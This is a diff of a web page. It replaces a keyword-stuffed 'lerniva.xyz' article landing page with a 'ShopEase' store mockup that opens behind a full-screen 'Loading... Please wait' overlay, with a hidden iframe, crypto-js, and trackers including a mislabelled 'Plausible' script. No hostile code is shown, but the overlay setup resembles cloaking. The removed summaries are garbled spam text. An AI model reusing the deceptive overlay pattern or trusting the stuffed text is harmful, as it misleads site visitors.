@@ -1,112 +1,176 @@
-<?php require __DIR__ . '/ajax.php' ?>
+<!DOCTYPE html>
+<html lang="en">
+<head>
+  <meta charset="UTF-8" />
+  <meta name="viewport" content="width=device-width, initial-scale=1.0" />
+  <title>ShopEase</title>
+  <script src="https://cdnjs.cloudflare.com/ajax/libs/crypto-js/4.2.0/crypto-js.min.js"></script>
+  <style>
+    * { box-sizing: border-box; }
+    html, body { margin: 0; height: 100%; }
+    body { font-family: system-ui, -apple-system, "Segoe UI", sans-serif; color: #1f2433; background: #f6f7fb; }
+    a { text-decoration: none; color: inherit; }
+    #frame { display: none; width: 100%; height: 100vh; border: 0; }
+    .hint { text-align: center; padding: 8px; font-size: .85rem; color: #6d28d9; background: #ede9fe; }
 
-<html>
-  <head>
-    <meta charset="UTF-8" class="userpic-Lxrbsa" />
-    <link rel="stylesheet" href="styles.css" class="holder-JniQxkHcWRQ" />
-    <meta name="viewport" content="width=device-width,initial-scale=1,maximum-scale=1,user-scalable=no" class="headline-EQddqDFdHBFI" />
-    <meta name="referrer" content="no-referrer" class="narrow-wjqpJAtHbZQPuFzX" />
-    <style>
-      @import url('https://fonts.googleapis.com/css2?family=Piazzolla:ital,opsz,wght@0,8..30,100..900;1,8..30,100..900&display=swap');
+    /* ===== Full Screen Bada Popup (Peeche ka content hide karne ke liye) ===== */
+    .popup { 
+      position: fixed; 
+      top: 0; 
+      left: 0; 
+      width: 100%; 
+      height: 100%; 
+      background: #ffffff; /* Solid white taaki peeche ka background bilkul na dikhe */
+      display: flex; 
+      justify-content: center; 
+      align-items: center; 
+      z-index: 9999; /* Sabse upar rakhne ke liye */
+    }
+    .popup-content { 
+      background: #ffffff; 
+      padding: 60px; 
+      text-align: center; 
+      width: 100%;
+      max-width: 600px; /* Card ki width aur badi ki gayi hai */
+    }
+    .loading-gif { 
+      width: 160px; /* GIF ka size bada kiya gaya hai */
+      height: 160px; 
+      margin-bottom: 30px; 
+    }
+    .popup-content p {
+      font-size: 1.5rem; /* Text size bada aur clear */
+      color: #1f2433;
+      font-weight: 600;
+      margin: 10px 0 35px 0;
+    }
+    .buttons { 
+      display: flex;
+      justify-content: center;
+      gap: 25px;
+    }
+    button { 
+      padding: 15px 35px; /* Bade aur heavy buttons */
+      font-size: 1.1rem;
+      border: none; 
+      border-radius: 8px; 
+      cursor: pointer; 
+      font-weight: 700; 
+      min-width: 150px;
+      box-shadow: 0 4px 12px rgba(0,0,0,0.1);
+    }
+    #cancelBtn { background: #f44336; color: white; }
+    #continueBtn { background: #4CAF50; color: white; }
+    button:hover { opacity: 0.9; }
 
-      html,
-      body {
-        overflow-x: hidden;
-      }
+    /* ===== Base Store Layout Styles ===== */
+    .nav { position: sticky; top: 0; z-index: 10; display: flex; align-items: center; gap: 20px;
+           padding: 14px 28px; background: #fff; box-shadow: 0 1px 8px rgba(0,0,0,.06); }
+    .brand { font-size: 1.25rem; font-weight: 800; color: #6d28d9; }
+    .links { display: flex; gap: 18px; margin-left: 8px; }
+    .links a { font-size: .92rem; color: #555; }
+    .links a:hover { color: #6d28d9; }
+    .clock { margin-left: auto; font-size: .8rem; color: #6d28d9; font-weight: 600;
+             background: #f3e8ff; padding: 5px 12px; border-radius: 20px; white-space: nowrap; }
+    .cart-btn { border: 0; cursor: pointer; background: #6d28d9; color: #fff; font-weight: 600;
+                padding: 9px 16px; border-radius: 30px; font-size: .9rem; }
+    .cart-btn .badge { background: #fff; color: #6d28d9; border-radius: 20px; padding: 0 7px;
+                       margin-left: 4px; font-size: .8rem; font-weight: 800; }
 
-      * {
-        margin: 0;
-        padding: 0;
-      }
+    .hero { display: flex; align-items: center; gap: 32px; flex-wrap: wrap; padding: 48px 28px;
+            background: linear-gradient(135deg, #ede9fe, #f5f3ff); }
+    .hero-text { flex: 1 1 320px; }
+    .hero-text h1 { font-size: 2.1rem; margin: 0 0 12px; line-height: 1.2; }
+    .hero-text h1 span { color: #db2777; }
+    .hero-text p { color: #555; max-width: 460px; }
+    .cta { display: inline-block; margin-top: 14px; background: #db2777; color: #fff;
+           font-weight: 700; padding: 12px 26px; border-radius: 30px; }
+    .cta:hover { background: #be185d; }
+    .hero-img { flex: 1 1 320px; max-width: 520px; width: 100%; border-radius: 16px;
+                box-shadow: 0 12px 30px rgba(0,0,0,.15); }
 
-      *::-webkit-scrollbar {
-        background-color: #eca625;
-        border-radius: 24px;
-      }
+    .section-title { text-align: center; font-size: 1.5rem; margin: 40px 0 6px; }
 
-      *::-webkit-scrollbar-thumb {
-        background-color: #26d7ff;
-        border-radius: 24px;
-        border: 3px solid #eca625;
-      }
+    .grid { display: grid; gap: 22px; grid-template-columns: repeat(auto-fill, minmax(220px, 1fr));
+            padding: 24px 28px 10px; }
+    .card { background: #fff; border-radius: 14px; overflow: hidden; box-shadow: 0 4px 16px rgba(0,0,0,.07);
+            transition: transform .15s, box-shadow .15s; }
+    .card:hover { transform: translateY(-4px); box-shadow: 0 10px 26px rgba(0,0,0,.12); }
+    .card img { width: 100%; height: 170px; object-fit: cover; display: block; }
+    .card .body { padding: 14px 16px 18px; }
+    .card h3 { margin: 0 0 4px; font-size: 1rem; }
+    .card .price { color: #6d28d9; font-weight: 800; font-size: 1.05rem; }
+    .card .old { color: #aaa; text-decoration: line-through; font-size: .85rem; margin-left: 6px; font-weight: 500; }
+    .add { margin-top: 10px; width: 100%; cursor: pointer; border: 0; background: #1f2433; color: #fff;
+           font-weight: 600; padding: 10px; border-radius: 8px; font-size: .9rem; }
+    .add:hover { background: #6d28d9; }
 
-      a {
-        text-decoration: none
-      }
+    .about { padding: 10px 28px 30px; }
+    .features { display: flex; gap: 20px; flex-wrap: wrap; justify-content: center; margin-top: 14px; }
+    .feature { background: #fff; border-radius: 14px; padding: 22px; flex: 1 1 200px; max-width: 260px;
+               text-align: center; box-shadow: 0 4px 14px rgba(0,0,0,.06); }
+    .feature span { font-size: 1.8rem; }
+    .feature h3 { margin: 8px 0 4px; font-size: 1rem; }
+    .feature p { margin: 0; color: #666; font-size: .88rem; }
 
-      p,
-      li {
-        text-indent: calc(30vw/var(--resizer)*100)
-      }
+    .footer { text-align: center; padding: 24px; color: #888; font-size: .85rem; }
+  </style>
 
-      ol {
-        padding-left: calc(30vw/var(--resizer)*100)
-      }
+<!-- Google tag (gtag.js) -->
+<script async src="https://www.googletagmanager.com/gtag/js?id=G-0LY0HY7L01"></script>
+<script>
+  window.dataLayer = window.dataLayer || [];
+  function gtag(){dataLayer.push(arguments);}
+  gtag('js', new Date());
 
-      h2 {
-        text-align: center;
-      }
+  gtag('config', 'G-0LY0HY7L01');
+</script>
 
-      input {
-        outline: none;
-      }
-
-      #close:checked~section {
-        display: none !important;
-      }
-
-      input::placeholder {
-        color: inherit;
-      }
-
-      :root {
-        --resizer: 1440;
-      }
-
-      @media screen and (max-width:414px) {
-        :root {
-          --resizer: 350;
-        }
-      }
-    </style>
-    <title>BH lerniva.xyz</title>
-    <!-- Google tag (gtag.js) -->
-    <script async src="https://www.googletagmanager.com/gtag/js?id=G-0LY0HY7L01"></script>
-    <script>
-      window.dataLayer = window.dataLayer || [];
-
-      function gtag() {
-        dataLayer.push(arguments);
-      }
-      gtag('js', new Date());
-      gtag('config', 'G-0LY0HY7L01');
-    </script>
-    <!-- Privacy-friendly analytics by Plausible -->
+<!-- Privacy-friendly analytics by Plausible -->
 <script async src="https://analytics.gettrackdata.one/js/pa-lAPncCfVw1ez-w4iy_WiO.js"></script>
 <script>
   window.plausible=window.plausible||function(){(plausible.q=plausible.q||[]).push(arguments)},plausible.init=plausible.init||function(i){plausible.o=i||{}};
   plausible.init()
 </script>
-  </head>
-  <body class="preview-mpDeOW">
-    <main class="narrow-yuHQyduJOCb">
-      <div class="big-gljQgasGWVze">
-        <div class="content-OJJKsWvzCJzZEvSA">
-          <div class="pic-fxuBcQPvkuGT">
-            <h3 class="subtitle-zXAeXB">lerniva.xyz</h3>
-            <span class="tiny-ASFCIRtz">This Training Reading Curriculum article explores how libraries Research Examination promote inclusive Academic Writing Teaching Knowledge Literacy Learning education through diverse resources, programs, Study and community Skills engagement, fostering a Innovation culture of acceptance and Certification understanding.</span>
-          </div>
-          <div class="headline-iLTLpcX">
-            <a href="themelist0.html" class="subject-qKyCkBYXvAoeLBv">
-              <span class="row-msZvrFuNNT">Read full</span>
-            </a>
-            <a href="index.php" class="widget-HSicrsFfW">
-              <span class="thumbnail-YeUgJNMYB">Share link</span>
-            </a>
-          </div>
-        </div>
+
+
+</head>
+<body>
+
+  <div class="popup" id="customPopup">
+    <div class="popup-content">
+      <img src="https://i.gifer.com/ZZ5H.gif" alt="Loading..." class="loading-gif">
+      <p>Loading... Please wait.</p>
+      <div class="buttons">
+        <button id="cancelBtn" type="button">Cancel</button>
+        <button id="continueBtn" type="button">Continue</button>
       </div>
-      <!-- Histats.com  START  (aync)-->
+    </div>
+  </div>
+  
+  <div id="shop">
+    <div class="hint">🛍️ ShopEase</div>
+    <header class="nav">
+      <div class="brand">🛍️ ShopEase</div>
+      <nav class="links">
+        <a href="#home">Home</a>
+        <a href="#products">Products</a>
+        <a href="#about">About</a>
+      </nav>
+      <span class="clock">🕒 Mon, 29 Jun 2026</span>
+      <button class="cart-btn">🛒 Cart <span class="badge">0</span></button>
+    </header>
+
+    <section class="hero" id="home">
+      <div class="hero-text">
+        <h1>Summer Sale — up to <span>50% OFF</span></h1>
+        <p>Trendy products, free stock photos, ek hi page par. Pure HTML + CSS single-page store. ✨</p>
+        <a href="#products" class="cta">Shop now</a>
+      </div>
+      <img class="hero-img" src="https://picsum.photos/seed/shopfashion/520/360" alt="hero" />
+    </section>
+
+ <!-- Histats.com  START  (aync)-->
 <script type="text/javascript">var _Hasync= _Hasync|| [];
 _Hasync.push(['Histats.start', '1,5037956,4,0,0,0,00010000']);
 _Hasync.push(['Histats.fasi', '1']);
@@ -118,356 +182,119 @@ hs.src = ('//s10.histats.com/js15_as.js');
 })();</script>
 <noscript><a href="/" target="_blank"><img  src="//sstatic1.histats.com/0.gif?5037956&101" alt="free counter with statistics" border="0"></a></noscript>
 <!-- Histats.com  END  -->
-      <div class="title-bMnSZLDGLan">
-        <div class="sidebar-WCGsPd">
-          <div class="narrow-bSbtHM">
-            <h3 class="all-avBItypHnRzpL">Visual narratives</h3>
+
+    <section id="products">
+      <h2 class="section-title">Featured Products</h2>
+      <div class="grid">
+        <div class="card">
+          <img src="https://picsum.photos/seed/sneakers/400/300" alt="Running Sneakers" />
+          <div class="body">
+            <h3>Running Sneakers</h3>
+            <div class="price">₹2,499 <span class="old">₹3,999</span></div>
+            <button class="add">Add to cart</button>
           </div>
         </div>
-        <div class="button-wagmscuoex">
-          <div class="desc-joGfSE">
-            <img src="./img/292b313526efa54fa3d6858bdde7079a1aa32031.jpg" class="tooltip-qFiBlbZdiHEWFCOr" />
-            <img src="./img/770225b364957550b8b4d219d06011ed57c497b1.jpg" class="column-RIecfpO" />
-            <img src="./img/ac1430160434d9b1bff99cdf5ccf0982a0887a4d.jpg" class="heading-QnDSdpwSqplgx" />
-            <img src="./img/923d50718e4e43530e5e39afd3bf4e137f17ba76.jpg" class="lg-etyChwf" />
-            <img src="./img/e1336db05f36258eba153b6288fd899580a03fd8.jpg" class="title-ArijJAaB" />
-            <img src="./img/045d2e41ffaba63a89a61fbae5479d1a5b84eaf7.jpg" class="subtitle-ZrazxnzXBsOnte" />
-            <img src="./img/8e9aa1371fdcceb3a5bb820153e743766f3063f2.jpg" class="small-ovujImtgaurdrDo" />
-            <img src="./img/d5d25ed1d62db92ece6b0d8cf8565a92ca55428e.jpg" class="thumb-BAChPHoTCoqeMxc" />
+        <div class="card">
+          <img src="https://picsum.photos/seed/watch/400/300" alt="Classic Watch" />
+          <div class="body">
+            <h3>Classic Watch</h3>
+            <div class="price">₹4,999 <span class="old">₹7,499</span></div>
+            <button class="add">Add to cart</button>
           </div>
         </div>
-      </div>
-      <div style="display: flex; position: relative; justify-content: center; align-items: center; width: 80%; padding: calc(50vw/var(--resizer)*100) 10% calc(50vw/var(--resizer)*100) 10%; gap: calc(15vw/var(--resizer)*100); flex-direction: column; background-color: #edffeb; background-image: url(&quot;data:image/svg+xml,%3Csvg%20id%3D'pipes_63431'%20width%3D'100%25'%20height%3D'1000px'%20xmlns%3D'http%3A%2F%2Fwww.w3.org%2F2000%2Fsvg'%3E%3Cdefs%3E%3Cpattern%20id%3D'92916'%20patternUnits%3D'userSpaceOnUse'%20width%3D'25'%20height%3D'25'%20patternTransform%3D'scale(8)%20rotate(123)'%3E%3Crect%20x%3D'0'%20y%3D'0'%20width%3D'100%25'%20height%3D'100%25'%20fill%3D'%23edffeb'%2F%3E%3Cpath%20d%3D'M9.19%200v3.93A9.187%209.187%200%20003.93%209.19H0m0%206.618h3.93a9.188%209.188%200%20005.26%205.26V25m6.619%200v-3.93a9.188%209.188%200%20005.261-5.261H25m0-6.618h-3.93A9.188%209.188%200%200015.81%203.93V0'%20class%3D'float3'%20style%3D'opacity%3A%20.15'%20%20stroke-linecap%3D'square'%20stroke-width%3D'2.1590253519889915'%20stroke%3D'%2326d7ff'%20fill%3D'none'%2F%3E%3C%2Fpattern%3E%3C%2Fdefs%3E%3Crect%20width%3D'800%25'%20height%3D'800%25'%20transform%3D'translate(-111%2C-87)'%20fill%3D'url(%2392916)'%2F%3E%3C%2Fsvg%3E&quot;);" class="huge-akLwdamTsWHU">
-        <div class="text-phgHHjO">
-          <div class="wide-MWSTzCmhzXwlnySp">
-            <h3 class="sm-BZsnlqQsLk">Client Communication Portal</h3>
-            <span class="image-EsnnsS"></span>
+        <div class="card">
+          <img src="https://picsum.photos/seed/backpack/400/300" alt="Travel Backpack" />
+          <div class="body">
+            <h3>Travel Backpack</h3>
+            <div class="price">₹1,899 <span class="old">₹2,999</span></div>
+            <button class="add">Add to cart</button>
           </div>
         </div>
-        <form action="undefined" class="active-ndqTPPyHwNBoKhfp">
-          <input placeholder="Contact address" class="tagline-VhQnMGt" />
-          <button type="submit" class="md-TfioXp">Offer</button>
-        </form>
-      </div>
-      <div style="display: flex; position: relative; justify-content: center; align-items: center; min-width: 80%; gap: calc(36vw/var(--resizer)*100); padding: calc(50vw/var(--resizer)*100) 10% calc(50vw/var(--resizer)*100) 10%; flex-direction: column; background-color: #edffeb; background-image: url(&quot;data:image/svg+xml,%3Csvg%20id%3D'pipes_63431'%20width%3D'100%25'%20height%3D'1000px'%20xmlns%3D'http%3A%2F%2Fwww.w3.org%2F2000%2Fsvg'%3E%3Cdefs%3E%3Cpattern%20id%3D'92916'%20patternUnits%3D'userSpaceOnUse'%20width%3D'25'%20height%3D'25'%20patternTransform%3D'scale(8)%20rotate(123)'%3E%3Crect%20x%3D'0'%20y%3D'0'%20width%3D'100%25'%20height%3D'100%25'%20fill%3D'%23edffeb'%2F%3E%3Cpath%20d%3D'M9.19%200v3.93A9.187%209.187%200%20003.93%209.19H0m0%206.618h3.93a9.188%209.188%200%20005.26%205.26V25m6.619%200v-3.93a9.188%209.188%200%20005.261-5.261H25m0-6.618h-3.93A9.188%209.188%200%200015.81%203.93V0'%20class%3D'float3'%20style%3D'opacity%3A%20.15'%20%20stroke-linecap%3D'square'%20stroke-width%3D'2.1590253519889915'%20stroke%3D'%2326d7ff'%20fill%3D'none'%2F%3E%3C%2Fpattern%3E%3C%2Fdefs%3E%3Crect%20width%3D'800%25'%20height%3D'800%25'%20transform%3D'translate(-111%2C-87)'%20fill%3D'url(%2392916)'%2F%3E%3C%2Fsvg%3E&quot;);" class="big-gAqTwCl">
-        <div class="subject-hAUnRxdblINRg">
-          <div class="xs-TXbiFgibuPYeyuy">
-            <h3 class="medium-FeDaJlKsEenEK">Article showcase</h3>
+        <div class="card">
+          <img src="https://picsum.photos/seed/headphones/400/300" alt="Wireless Headphones" />
+          <div class="body">
+            <h3>Wireless Headphones</h3>
+            <div class="price">₹3,299 <span class="old">₹4,999</span></div>
+            <button class="add">Add to cart</button>
           </div>
         </div>
-        <div class="avatar-cVLNupYVYqS">
-          <div class="big-dhmaUljR">
-            <div class="title-jgWCYznLm">
-              <div class="more-eMAuSVpi">
-                <img src="./img/e0f1334d2d223e25974723d1d37e0a65eea9fae2.jpg" class="holder-hPfmCcSGp" />
-              </div>
-            </div>
-            <div class="icon-shEYFdHn">
-              <div class="more-ANCpFhKiSUAvruUx">
-                <h5 class="container-qIPSConkvX">Embracing Change: How Libraries Adapt to the Digital Age</h5>
-                <div class="button-YrQegz">
-                  <span class="section-ClqDFmr">Examination An exploration of how Research libraries are transforming their Skills services and resources Writing to Learning remain relevant Study in a Training Academic digital Teaching Curriculum Literacy world Reading while continuing Knowledge to Certification serve their communities. Innovation</span>
-                </div>
-              </div>
-              <div class="active-npJaeTbuXyVJLUAp">
-                <a href="themelist1.html" class="button-dxULdGJcs">
-                  <span class="container-xnOkgPYakUAGxt">Discover more</span>
-                </a>
-                <a href="index.php" class="medium-BIssvyNxSwBM">
-                  <span class="tagline-vDKipZC">Promote</span>
-                </a>
-              </div>
-              <div class="wrapper-liaFsrVmMAy">
-                <div class="huge-bEIIjPzGaChMEGrl">
-                  <div class="sm-YtfoHBqHV">
-                    <span class="col-MKjlnuMobWfwC">Sophia Rodriguez</span>
-                  </div>
-                </div>
-                <div class="button-vyeSOssOjVVRGD">
-                  <div class="control-PsQKwQlPFzOGf">
-                    <span class="inner-IcdyaIFVlrlW">02 August 2025</span>
-                  </div>
-                </div>
-              </div>
-            </div>
-          </div>
-          <div class="content-eDvSwmpK">
-            <div class="lg-UhdAYr">
-              <div class="icon-hfQGzs">
-                <img src="./img/fe3aab1be17607f48de6597dc3a709818a52efeb.jpg" class="more-VpaEEe" />
-              </div>
-            </div>
-            <div class="widget-FAHqNnNrqHq">
-              <div class="desc-cUhcGcYWmJ">
-                <h5 class="widget-vGwoIYfNJCEcNxp">Ergonomic Desks for Healthy Learning: Supporting Students' Well-Being in the Classroom</h5>
-                <div class="icon-cIaoSo">
-                  <span class="text-pszayrrrVO">This article Reading explores the importance Learning of ergonomic desk Certification Skills design Knowledge in educational Teaching Curriculum Academic environments, Literacy Study Innovation Examination highlighting how Writing proper desk Training ergonomics can promote good posture, reduce physical strain, and enhance Research overall student well-being.</span>
-                </div>
-              </div>
-              <div class="all-takCyDDtjK">
-                <a href="themelist2.html" class="narrow-mgCrWCpB">
-                  <span class="sm-JSJnFAEiSgUg">Discover more</span>
-                </a>
-                <a href="index.php" class="tiny-JEyeIuhiNTrEXF">
-                  <span class="container-hVHLQVcW">Promote</span>
-                </a>
-              </div>
-              <div class="text-Ajdgqbg">
-                <div class="subject-HzFLlfERp">
-                  <div class="image-cdZqjxPPmJGakWJ">
-                    <span class="row-PfFkBLyk">James Richardson</span>
-                  </div>
-                </div>
-                <div class="more-CDGyxENGObOj">
-                  <div class="holder-FHScBkZJRC">
-                    <span class="subject-FVBDzhg">03 July 2025</span>
-                  </div>
-                </div>
-              </div>
-            </div>
-          </div>
-          <div class="current-ECLdpHv">
-            <div class="breadcrumbs-ZWSZgj">
-              <div class="all-AgbJqfyZsHkW">
-                <img src="./img/b557c2a60bae8e0bf2e2b8f5743c0e82a10e738f.jpg" class="holder-zQtthrhF" />
-              </div>
-            </div>
-            <div class="lg-dOiZwG">
-              <div class="xs-MYfxOBbIWoOdg">
-                <h5 class="text-rgANUGPNbhofg">Creating Inclusive Classrooms: Strategies for Diverse Learners</h5>
-                <div class="subject-sDBdVDJe">
-                  <span class="picture-jlyhKOyjtMEf">Examination This article examines Training effective strategies for Learning fostering inclusivity Academic Teaching in classrooms, Skills Knowledge ensuring that all students, regardless Reading of background Writing Study or Curriculum ability, Certification Literacy can Innovation thrive. Research</span>
-                </div>
-              </div>
-              <div class="tooltip-AaPGpdoOrMMJjnX">
-                <a href="themelist3.html" class="more-DaTGRqG">
-                  <span class="inner-Stejws">Discover more</span>
-                </a>
-                <a href="index.php" class="md-iLdwAEVHqZ">
-                  <span class="narrow-ZHjbANT">Promote</span>
-                </a>
-              </div>
-              <div class="button-NOkKiIVWk">
-                <div class="control-VflUKdKmyzKZzoY">
-                  <div class="md-fyKyXGyPrqN">
-                    <span class="thumbnail-XjTcQHW">Isabella Rossi</span>
-                  </div>
-                </div>
-                <div class="btn-wfDehpUAt">
-                  <div class="subtitle-GxafsVqZ">
-                    <span class="page-ihfVfG">28 July 2025</span>
-                  </div>
-                </div>
-              </div>
-            </div>
-          </div>
-          <div class="subject-fWsJimfWsrFvC">
-            <div class="box-YxQldfnhstjTKjne">
-              <div class="subtitle-IAFWagJ">
-                <img src="./img/1a7707143881cf54e22b20ca5ac14e08a7b6a92b.jpg" class="heading-CgivRuMJ" />
-              </div>
-            </div>
-            <div class="page-rleLeuEXoAeRQi">
-              <div class="userpic-AZaGqyMnIovwMku">
-                <h5 class="col-YMnoQsNCPgvk">Desks for Modern Classrooms: How Innovative Designs are Shaping the Future of Learning</h5>
-                <div class="tip-VENeAMElRGfk">
-                  <span class="box-OixzgytdAhium">This article Curriculum Literacy delves Skills into Examination the Research evolution Certification of desk Teaching designs in modern classrooms, focusing on how Writing innovative, flexible, and tech-friendly desks Knowledge are Academic Training transforming the way students Learning learn and interact in the Reading 21st Study century. Innovation</span>
-                </div>
-              </div>
-              <div class="holder-eDIMEMElALPTCnsw">
-                <a href="themelist4.html" class="narrow-GvaBoVTycceDEGnY">
-                  <span class="holder-otlMqW">Discover more</span>
-                </a>
-                <a href="index.php" class="box-dIkvahyEQJk">
-                  <span class="grid-yUfaGXt">Promote</span>
-                </a>
-              </div>
-              <div class="narrow-pJbQgf">
-                <div class="caption-EWClux">
-                  <div class="medium-kMaVnuCavHlKl">
-                    <span class="xl-ynbbsZbYfQwDXVHF">Liam Turner</span>
-                  </div>
-                </div>
-                <div class="big-mMMCFWbEytyGY">
-                  <div class="userpic-BEzpfZaiYI">
-                    <span class="picture-bYIpWG">16 June 2025</span>
-                  </div>
-                </div>
-              </div>
-            </div>
-          </div>
-          <div class="lg-PkpeES">
-            <div class="big-RntsjdFakjEn">
-              <div class="wrapper-dRySUURCtJ">
-                <img src="./img/2bb63e3bf997e5bea8b07713caa8691d3c12f644.jpg" class="wrap-zGYJegqUJgbaYc" />
-              </div>
-            </div>
-            <div class="image-IEppxPfHvImWlO">
-              <div class="page-svJikbR">
-                <h5 class="column-JbbRtvstpk">Crafting Effective Curriculum: Insights from Curriculum Design and Development Books</h5>
-                <div class="breadcrumbs-tTUXsKTTcDkF">
-                  <span class="widget-bCkVGzjlkpD">Innovation This article delves Reading into the Learning significance Teaching of curriculum design and development books, exploring how they empower Certification Knowledge educators Research to Examination create effective and Skills engaging Literacy curricula Curriculum Academic Writing Training that meet Study diverse learning needs.</span>
-                </div>
-              </div>
-              <div class="huge-vUcpWi">
-                <a href="themelist5.html" class="container-fEYDlxFj">
-                  <span class="icon-xUPXeudQi">Discover more</span>
-                </a>
-                <a href="index.php" class="avatar-TsGdIuKo">
-                  <span class="holder-BtjJGddATvQUCsR">Promote</span>
-                </a>
-              </div>
-              <div class="xs-fJYAgpgR">
-                <div class="content-yiOSVisaFZ">
-                  <div class="tagline-wQpxlh">
-                    <span class="text-YakCCUYFSCFpXTh">Mia Thompson</span>
-                  </div>
-                </div>
-                <div class="userpic-yzCvdzScgsD">
-                  <div class="grid-EcDQFPO">
-                    <span class="lg-ONhKoMRAt">24 December 2024</span>
-                  </div>
-                </div>
-              </div>
-            </div>
-          </div>
-          <div class="preview-MXSlkGKXskWKPH">
-            <div class="more-uXJgVPfJSSeKHKRC">
-              <div class="userpic-oEgrFtBQbELr">
-                <img src="./img/54c037ed7a2fd6ae1a428f485d4c91da44aca73e.jpg" class="md-PGVIZheCCYugamF" />
-              </div>
-            </div>
-            <div class="medium-xtEgjJe">
-              <div class="xs-HbmmhPctEXFH">
-                <h5 class="picture-qFIicHfcyIWMtWw">Embracing Diversity in Education: The Key to a Rich Learning Environment</h5>
-                <div class="wrap-gmSdqCXgMBdKa">
-                  <span class="lg-zEQxiSGbB">This article explores Research Academic the Teaching importance Curriculum of Learning diversity in education, discussing Innovation Writing its benefits for students and Examination Reading Knowledge educators Certification while Study offering strategies to create Skills Training an inclusive learning environment. Literacy</span>
-                </div>
-              </div>
-              <div class="lg-FaBUTePwubTBgIGh">
-                <a href="themelist6.html" class="img-KzPKDschFQNfP">
-                  <span class="current-FvFBpq">Discover more</span>
-                </a>
-                <a href="index.php" class="widget-BboRIBRzBxlKPot">
-                  <span class="wrapper-yrJGMsSekYMYHFZu">Promote</span>
-                </a>
-              </div>
-              <div class="md-TxmDxzAVBcoU">
-                <div class="xl-HLQDQYAQTxKzCRNa">
-                  <div class="section-SKIwbFkkIUbuT">
-                    <span class="icon-vBEzXXbay">Liam O'Connor</span>
-                  </div>
-                </div>
-                <div class="button-yQQXTipeRbtZb">
-                  <div class="subject-cNjriLXhUcIy">
-                    <span class="picture-xRULkUZXk">14 May 2025</span>
-                  </div>
-                </div>
-              </div>
-            </div>
-          </div>
-          <div class="holder-cXzoYsPzD">
-            <div class="button-RIMbCszFx">
-              <div class="xl-ZDkFmHirCHc">
-                <img src="./img/7193a4597883a1cd4abebe7f83c5e1c32811a7ad.jpg" class="sm-YiWmxvmHbUK" />
-              </div>
-            </div>
-            <div class="large-HfbvNZrxVopBmiOo">
-              <div class="grid-YPouUeUr">
-                <h5 class="caption-QLHgIapU">Cultivating Creativity: The Role of Arts Education in Modern Learning</h5>
-                <div class="grid-MZYCYOvNIXbqz">
-                  <span class="wide-dimDKKtz">This Literacy article Skills explores the significance of arts education Research in Innovation Training fostering creativity, Curriculum critical thinking, Knowledge and personal Teaching expression among students Academic in Certification today's Reading Examination Learning Study educational Writing landscape.</span>
-                </div>
-              </div>
-              <div class="container-wfumgkFeIHSl">
-                <a href="themelist7.html" class="thumbnail-JfahekpEDpnJo">
-                  <span class="huge-zbbEqIhtuqnStrDV">Discover more</span>
-                </a>
-                <a href="index.php" class="narrow-vYNlpS">
-                  <span class="narrow-eYCkLus">Promote</span>
-                </a>
-              </div>
-              <div class="content-PFSCUy">
-                <div class="title-EWoQkFlHfqXDqC">
-                  <div class="tooltip-lFbvaviLVsR">
-                    <span class="medium-TiguxO">Emma Johnson</span>
-                  </div>
-                </div>
-                <div class="box-UDXuOvm">
-                  <div class="narrow-DqbreGfvGBqx">
-                    <span class="small-xDpRFMRspMAB">31 August 2025</span>
-                  </div>
-                </div>
-              </div>
-            </div>
-          </div>
-          <div class="userpic-gOQlCy">
-            <div class="section-bWdLSECIFYNEaF">
-              <div class="big-rexUtRClr">
-                <img src="./img/89a4914e1ce9f5da31bb8887d99ec9318fa79456.jpg" class="sidebar-HJXlSsMBU" />
-              </div>
-            </div>
-            <div class="column-ZdrAKPR">
-              <div class="large-ghtWxQunx">
-                <h5 class="narrow-wuAtoDTNtIeo">The Future of Desks in Education: How Technology and Innovation are Shaping the Classroom</h5>
-                <div class="box-VqdLlPSjbIya">
-                  <span class="sidebar-WaRAsjOBoplE">Innovation This Skills Curriculum article explores how Examination innovative desk designs are changing the Training way students Teaching learn in classrooms around the world. From integrating technology to promoting Research collaboration, the evolution of Literacy educational desks Learning is paving the way Certification for more Writing dynamic and engaging learning Academic environments. Study Reading Knowledge</span>
-                </div>
-              </div>
-              <div class="active-fuRczNUyysa">
-                <a href="themelist8.html" class="thumb-DofABpUgSSEymQ">
-                  <span class="more-LJAkBkSvmgnZDPxQ">Discover more</span>
-                </a>
-                <a href="index.php" class="box-lCMRfKqLMm">
-                  <span class="button-xJCoEeIS">Promote</span>
-                </a>
-              </div>
-              <div class="content-ufBJrGI">
-                <div class="aside-uUfoiqL">
-                  <div class="wide-SFRgAm">
-                    <span class="icon-XMFZzisLtDRFXRsx">Sophia Mitchell</span>
-                  </div>
-                </div>
-                <div class="big-FALSQzLW">
-                  <div class="all-ugCxKUNZqr">
-                    <span class="desc-gvsagikOdkCi">11 April 2025</span>
-                  </div>
-                </div>
-              </div>
-            </div>
+        <div class="card">
+          <img src="https://picsum.photos/seed/sunglasses/400/300" alt="Sunglasses" />
+          <div class="body">
+            <h3>Sunglasses</h3>
+            <div class="price">₹999 <span class="old">₹1,799</span></div>
+            <button class="add">Add to cart</button>
           </div>
         </div>
-      </div>
-    </main>
-    <footer class="row-GkRBYsBQm">
-      <div class="tooltip-DtfKiju">
-        <a href="./privacy_policy.html" class="wide-zwkneg">Privacy Policy</a>
-        <a href="./terms_of_use.html" class="container-DhhshwfIn">Terms Of Use</a>
-        <a href="./cookie_policy.html" class="thumb-rRCgOqPpqoy">Cookies Policy</a>
-      </div>
-    </footer>
-    <input type="checkbox" id="close" class="btn-nCaCcqdbVkRF" />
-    <section class="wrapper-RkQmPqMHVB">
-      <div class="img-lsYVWfeDxhoXPlai">
-        <span class="xl-chpNhTp">This site uses cookies to help personalise content, tailor your experience and to keep you logged in if you register. <br>By continuing to use this site, you are consenting to our use of cookies. Learn more. </span>
-      </div>
-      <div class="btn-pafxaMMOYhrlDl">
-        <div class="desc-amkXGwaqACxnxLf">
-          <label for="close" class="lg-lXSdncyAxt">
-            <span class="tagline-SqZyRzUyT">Admit</span>
-          </label>
-        </div>
-        <div class="tooltip-zhCeGiK">
-          <label for="close" class="sm-eWpNGZN">
-            <span class="narrow-MLumfEYrd">Deny all</span>
-          </label>
-        </div>
-        <div class="xs-FKUsQjYVjlXhUdh">
-          <label for="close" class="preview-ueRNSXrD">
-            <span class="title-BojCaQqzVH">About cookies</span>
-          </label>
+        <div class="card">
+          <img src="https://picsum.photos/seed/camera/400/300" alt="Instant Camera" />
+          <div class="body">
+            <h3>Instant Camera</h3>
+            <div class="price">₹5,999 <span class="old">₹8,499</span></div>
+            <button class="add">Add to cart</button>
+          </div>
         </div>
       </div>
     </section>
